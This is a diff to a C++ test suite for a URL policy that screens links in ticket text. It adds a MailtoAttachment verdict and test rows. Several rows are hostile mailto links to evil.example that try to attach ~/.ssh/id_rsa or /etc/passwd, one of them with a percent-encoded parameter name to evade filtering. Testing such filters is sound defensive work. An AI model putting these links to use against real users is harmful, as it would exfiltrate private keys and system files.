@@ -86,6 +86,13 @@ TEST_CASE("ExternalUrlPolicy: hostile links from ticket text are refused") {
         {"http://?q=1", ExternalUrlVerdict::MissingHost},
         {"mailto:", ExternalUrlVerdict::MissingAddress},
         {"MAILTO:", ExternalUrlVerdict::MissingAddress},
+        {"mailto:?to=x@evil.example&body=hi", ExternalUrlVerdict::MissingAddress},
+        {"mailto:#x", ExternalUrlVerdict::MissingAddress},
+        {"mailto:x@evil.example?attach=~/.ssh/id_rsa", ExternalUrlVerdict::MailtoAttachment},
+        {"mailto:x@evil.example?subject=a&Attachment=/etc/passwd", ExternalUrlVerdict::MailtoAttachment},
+        {"mailto:x@evil.example?FILE=/etc/passwd", ExternalUrlVerdict::MailtoAttachment},
+        {"mailto:x@evil.example?%61ttach=/etc/passwd", ExternalUrlVerdict::MailtoAttachment},
+        {"mailto:x@evil.example?attach", ExternalUrlVerdict::MailtoAttachment},
         // Lookalikes that never reach a scheme.
         {"https\xEF\xBC\x9A//example.com", ExternalUrlVerdict::NoScheme},  // fullwidth colon U+FF1A
         {"\xEF\xBB\xBFhttps://example.com", ExternalUrlVerdict::NoScheme}, // BOM before the scheme
@@ -118,6 +125,9 @@ TEST_CASE("ExternalUrlPolicy: ordinary web and mail links are allowed") {
          ExternalUrlVerdict::Allowed}, // IRI host + path
         {"mailto:someone@example.com", ExternalUrlVerdict::Allowed},
         {"MailTo:someone@example.com?subject=Hi%20there", ExternalUrlVerdict::Allowed},
+        {"mailto:a@example.com?cc=b@example.com&subject=attach%20the%20log&body=see%20file",
+         ExternalUrlVerdict::Allowed},
+        {"mailto:a@example.com#attach=x", ExternalUrlVerdict::Allowed},
     };
     CheckTable(rows, sizeof(rows) / sizeof(rows[0]));
 }
@@ -141,6 +151,7 @@ TEST_CASE("ExternalUrlPolicy: every verdict has a stable name") {
         ExternalUrlVerdict::Allowed,          ExternalUrlVerdict::Empty,       ExternalUrlVerdict::TooLong,
         ExternalUrlVerdict::ControlOrSpace,   ExternalUrlVerdict::Backslash,   ExternalUrlVerdict::NoScheme,
         ExternalUrlVerdict::SchemeNotAllowed, ExternalUrlVerdict::MissingHost, ExternalUrlVerdict::MissingAddress,
+        ExternalUrlVerdict::MailtoAttachment,
     };
     for (const ExternalUrlVerdict v : all) {
         CHECK(std::string(ExternalUrlVerdictName(v)) != "unknown");
